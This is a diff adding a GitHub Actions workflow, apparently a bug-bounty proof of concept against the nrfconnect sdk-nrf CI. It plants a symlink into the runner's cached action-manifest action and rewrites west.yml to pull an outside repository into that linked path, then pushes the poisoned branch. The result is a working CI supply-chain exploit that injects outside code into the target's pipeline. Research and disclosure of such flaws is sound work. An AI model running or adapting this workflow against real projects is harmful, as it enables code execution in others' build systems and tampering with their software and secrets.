@@ -1,0 +1,45 @@
+name: make-poc
+
+on:
+  push:
+    paths:
+      - '.github/workflows/make_poc.yml'
+
+permissions:
+  contents: write
+
+jobs:
+  make-poc:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Create poc branch from v3.0-branch
+        env:
+          GH_TOKEN: ${{ github.token }}
+        run: |
+          set -e
+          git clone --depth 1 --branch v3.0-branch https://github.com/nrfconnect/sdk-nrf.git repo
+          cd repo
+          git checkout -b poc-v30
+          ln -s /home/runner/work/_actions/zephyrproject-rtos/action-manifest/ea38f222cddfbbb9debb5f0239f4139ae2677ebb link
+          pip3 install --quiet pyyaml
+          python3 - <<'PY'
+          import yaml
+          with open('west.yml') as f:
+              d = yaml.safe_load(f)
+          for p in d['manifest']['projects']:
+              if p.get('name') == 'zephyr':
+                  p.clear()
+                  p.update({
+                      'name': 'zephyr',
+                      'url': 'https://github.com/mrteresteresearchsecurity-svg/bb-canary-pkg',
+                      'revision': 'main',
+                      'path': 'nrf/link/requests',
+                  })
+          with open('west.yml', 'w') as f:
+              yaml.safe_dump(d, f, sort_keys=False)
+          PY
+          git config user.email "poc@example.com"
+          git config user.name "bb-poc"
+          git add west.yml link
+          git commit -m "ci: canary symlink path poc"
+          git push "https://x-access-token:${GH_TOKEN}@github.com/mrteresteresearchsecurity-svg/sdk-nrf.git" poc-v30
